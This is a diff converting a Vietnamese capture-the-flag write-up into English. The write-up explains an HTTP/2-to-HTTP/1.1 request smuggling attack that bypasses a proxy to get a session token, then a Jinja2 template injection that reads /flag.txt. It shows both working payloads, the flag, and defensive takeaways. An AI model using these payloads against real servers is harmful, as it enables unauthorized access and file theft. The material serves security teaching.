@@ -1,43 +1,44 @@
-# Scp - Web Exploitation (Request Smuggling & SSTI)
-Tool: Burp Suite Professional, Web Browser
+# Scp: Request Smuggling & SSTI
 
-Flag: **CTF{ganzir_was_already_in_the_fire_plan}**
+**Event:** OmniCTF 2026 Quals · **Category:** Web · **Tools:** Burp Suite Professional, browser
+
+**Flag:** `CTF{ganzir_was_already_in_the_fire_plan}`
 
 ---
-## 1. Phân Tích Chức Năng Cửa Ngõ (Employee Access Relay)
 
-Khi truy cập vào hệ thống, ta được đưa đến một trang cấu hình hệ thống nội bộ, cụ thể là phần **Employee Access Relay**. Tại đây, hệ thống rò rỉ một số thông tin cực kỳ quan trọng về kiến trúc mạng:
+## 1. Recon: the Employee Access Relay
 
-*   **Edge Parser (Proxy phía ngoài):** Xử lý request HTTP và ưu tiên đọc header `Transfer-Encoding: chunked`.
-*   **Bridge Parser (Máy chủ backend):** Ưu tiên đọc header `Content-Length` trước khi chuyển tiếp các byte còn lại.
-*   **Mục tiêu:** Cần truy cập vào endpoint `GET /employee/session` kèm theo header `X-Employee-Gate: internal` để mở khóa phiên làm việc (session). Do cơ chế bảo mật, proxy phía ngoài sẽ chặn việc truy cập trực tiếp vào endpoint này.
+The landing page is an internal configuration page, the **Employee Access Relay**, and it leaks key details about the network architecture:
 
-Sự bất đồng bộ trong cách xử lý request giữa **Edge** và **Bridge** (một bên dùng TE, một bên dùng CL) chính là điều kiện hoàn hảo để khai thác lỗ hổng **HTTP Request Smuggling (TE.CL)**.
+* **Edge parser (outer proxy):** handles the HTTP request and prefers the `Transfer-Encoding: chunked` header.
+* **Bridge parser (backend):** prefers `Content-Length` and treats whatever bytes remain as the next request.
+* **Goal:** reach `GET /employee/session` with the header `X-Employee-Gate: internal` to unlock a session. The outer proxy blocks direct access to this endpoint.
+
+The edge and the bridge disagree on how to find the end of a request (one uses TE, the other CL). That mismatch is exactly the condition for **HTTP Request Smuggling**.
 
 <img width="2397" height="872" alt="image" src="https://github.com/user-attachments/assets/e8e55f25-2264-444b-a191-fbfc250e0011" />
 
 ---
-## 2. Khai Thác HTTP/2 Downgrade Request Smuggling (H2.TE)
 
-Bởi vì hệ thống hỗ trợ giao thức HTTP/2 ở mặt ngoài nhưng lại hạ cấp (downgrade) xuống HTTP/1.1 khi giao tiếp với máy chủ backend, ta có thể tiến hành tấn công **H2.TE Request Smuggling**. 
+## 2. Exploitation: HTTP/2 downgrade smuggling (H2.TE)
 
-Em sử dụng công cụ **Burp Suite** để cấu hình và gửi một HTTP/2 request giả mạo nhằm "buôn lậu" (smuggle) một request thứ hai vào bên trong. Như được thể hiện, payload khai thác được xây dựng như sau:
+The front end speaks HTTP/2 but downgrades to HTTP/1.1 when talking to the backend, so an **H2.TE** attack applies. In Burp Suite I crafted an HTTP/2 request that smuggles a second request inside the first:
 
 ```http
 POST /employee HTTP/2
-Host: ganzir-73b52e085462.inst.omnictf.com
+Host: <instance-host>
 Content-Type: text/plain
 Content-Length: 236
 
 POST /employee HTTP/1.1
-Host: ganzir-73b52e085462.inst.omnictf.com
+Host: <instance-host>
 Transfer-Encoding: chunked
 Content-Length: 4
 
 0
 
 GET /employee/session HTTP/1.1
-Host: ganzir-73b52e085462.inst.omnictf.com
+Host: <instance-host>
 X-Employee-Gate: internal
 Foo: x
 
@@ -45,53 +46,50 @@ Foo: x
 
 <img width="1845" height="466" alt="image" src="https://github.com/user-attachments/assets/ff9d8ebc-9627-4ebb-a416-a53252ca682e" />
 
-**Giải thích quá trình hoạt động:**
+**How it works:**
 
-* **Proxy mặt ngoài (Edge):** Chuyển đổi HTTP/2 thành HTTP/1.1 và giữ nguyên header `Transfer-Encoding: chunked` do ta tiêm vào. Nó đọc đến chunk `0` và cho rằng request thứ nhất đã kết thúc, sau đó chuyển toàn bộ gói tin ra phía sau.
-* **Máy chủ Backend (Bridge):** Nó nhìn thấy `Content-Length: 4`, do đó nó chỉ đọc đến ngay sau số `0`.
-* Phần dữ liệu còn sót lại trong bộ đệm của backend chính là request thứ hai `GET /employee/session...`. Backend sẽ coi đây là khởi đầu của một request mới hợp lệ đi từ mạng nội bộ vào.
+* **Edge:** converts HTTP/2 to HTTP/1.1 and keeps the injected `Transfer-Encoding: chunked` header. It reads up to the `0` chunk, considers the first request finished, and forwards the whole packet.
+* **Backend (bridge):** sees `Content-Length: 4`, so it reads only up to just after the `0`.
+* The leftover bytes in the backend's buffer are the second request, `GET /employee/session ...`. The backend treats it as the start of a new, legitimate request coming from the internal network.
 
-Kết quả của cuộc tấn công này là hệ thống xử lý request bí mật của ta và trả về một **JSON Web Token (JWT)** cấp quyền truy cập hợp lệ cho người dùng `cassie`, như được thấy trong tab JSON Web Token của Burp Suite ở file `image_567316.png`.
+The result: the backend processes my hidden request and returns a valid **JSON Web Token (JWT)** for the user `cassie` (visible in Burp's JSON Web Token tab).
 
 <img width="887" height="560" alt="image" src="https://github.com/user-attachments/assets/ebaaf7b4-53d4-490e-a53f-bac79bb47d8f" />
 
 ---
 
-## 3. Phân Tích Lỗ Hổng SSTI (Renderer)
+## 3. Finding the SSTI (Renderer)
 
-Sau khi có được session hợp lệ, hệ thống cấp cho ta quyền truy cập vào chức năng **Renderer** (Dùng để xem trước các mẫu thông báo khẩn cấp).
+With a valid session I get access to the **Renderer** (a preview tool for emergency notification templates). Its **Operator Notes** panel exposes backend details:
 
-Tại giao diện này (tham khảo file `image_5672fa.png`), phần **Operator Notes** để lộ các thông tin của backend:
-
-* **Engine:** Jinja2 (Template engine của Python).
+* **Engine:** Jinja2 (Python template engine).
 * **Variables:** `wave`, `vector`.
-* **Helper:** `read_file(path)` (Hàm tùy chỉnh được truyền thẳng vào môi trường template).
-* **Mục tiêu (Flag copy):** `/flag.txt`.
+* **Helper:** `read_file(path)`, a custom function injected into the template environment.
+* **Target (flag copy):** `/flag.txt`.
 
-Vì ứng dụng cho phép người dùng nhập trực tiếp dữ liệu vào ô "Template source" và engine Jinja2 sẽ render dữ liệu này, hệ thống dính lỗ hổng **Server-Side Template Injection (SSTI)**.
+The application renders whatever is typed into the "Template source" box with Jinja2, so it is vulnerable to **Server-Side Template Injection (SSTI)**.
 
 ---
 
-## 4. Lấy Flag (Giải Bài)
+## 4. Getting the flag
 
-Thay vì phải dùng các payload Object Traversal phức tạp để bypass sandbox (như `__class__.__base__...`), ta có thể lợi dụng trực tiếp hàm helper `read_file(path)` mà backend đã cung cấp sẵn trong ngữ cảnh của template.
-
-Ta chèn payload sau vào ô **Template source**:
+There is no need for a complex sandbox escape (`__class__.__base__...`): the backend already exposes `read_file(path)` in the template context. Payload for the **Template source** box:
 
 ```jinja2
 wave: {{ read_file('/flag.txt') }}
 vector: Ganzir lower transit spine
-
 ```
 
-Nhấn nút **Render Template**. Cú pháp `{{ }}` sẽ ra lệnh cho engine Jinja2 thực thi hàm `read_file` với đường dẫn là `/flag.txt`. Kết quả trả về sẽ được in thẳng ra màn hình hiển thị.
-
-Nhìn vào phần **Rendered Preview**, ta đã thu được cờ thành công!
+Clicking **Render Template** makes Jinja2 evaluate `{{ }}` and call `read_file('/flag.txt')`; the content appears in the **Rendered Preview**.
 
 <img width="1452" height="590" alt="image" src="https://github.com/user-attachments/assets/b256eccc-6e49-417c-b4b7-e2b56a20fa4b" />
 
 **Flag:** `CTF{ganzir_was_already_in_the_fire_plan}`
 
-```
-CTF{ganzir_was_already_in_the_fire_plan}
-```
+---
+
+## Takeaways
+
+* **Root cause:** a front end and a back end that disagree on message framing. Never trust a header that only one of the two parsers honors.
+* **Defense:** reject requests that carry both `Content-Length` and `Transfer-Encoding`, use HTTP/2 end to end, and strip hop-by-hop or smuggling-prone headers when downgrading.
+* **SSTI:** never render user input as a template; if previews are needed, use a sandboxed engine and do not expose file-reading helpers.
